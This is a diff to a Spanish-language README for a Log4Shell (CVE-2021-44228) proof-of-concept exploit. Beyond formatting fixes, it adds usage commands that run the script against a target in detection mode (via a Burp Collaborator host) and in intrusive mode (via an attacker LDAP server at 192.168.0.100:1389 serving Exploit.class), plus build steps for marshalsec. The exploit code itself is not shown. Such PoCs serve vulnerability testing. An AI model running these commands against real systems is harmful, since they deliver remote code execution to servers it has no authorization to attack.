@@ -1,7 +1,6 @@
 # Log4Shell 
 (CVE-2021-44228)
 
-
 # ☠️ Log4Shell PoC (CVE-2021-44228)
 
 Exploit de prueba para la vulnerabilidad crítica **Log4Shell** en Apache Log4j ≤ 2.14.1, que permite ejecución remota de código mediante inyecciones JNDI.
@@ -10,7 +9,7 @@ Exploit de prueba para la vulnerabilidad crítica **Log4Shell** en Apache Log4j 
 
 ---
 
-## 📦 Requisitos
+## Requisitos
 
 - Python 3.x
 - Java 8 o superior
@@ -20,7 +19,7 @@ Exploit de prueba para la vulnerabilidad crítica **Log4Shell** en Apache Log4j 
 
 ---
 
-## 🧪 Entorno de prueba local (opcional con Docker)
+## Entorno de prueba local (opcional con Docker)
 
 1. Ejecuta la app vulnerable:
    ```bash
@@ -28,9 +27,23 @@ Exploit de prueba para la vulnerabilidad crítica **Log4Shell** en Apache Log4j 
      ```
 
 2.	Accede a: http://localhost:8080
-  ```bash
+```bash
 git clone https://github.com/mbechler/marshalsec.git
 cd marshalsec
 mvn clean package -DskipTests
 ```
+
+---
+
+## Uso
+### Modo detección pasiva:
+```bash
+python3 log4shell_poc.py -u http://target.com -i burp.collab.net -m detect
+```
+
+### Modo intrusivo (requiere Exploit.class en tu HTTP):
+```bash
+python3 log4shell_poc.py -u http://target.com -i 192.168.0.100:1389 -m exploit
+```
+---
 
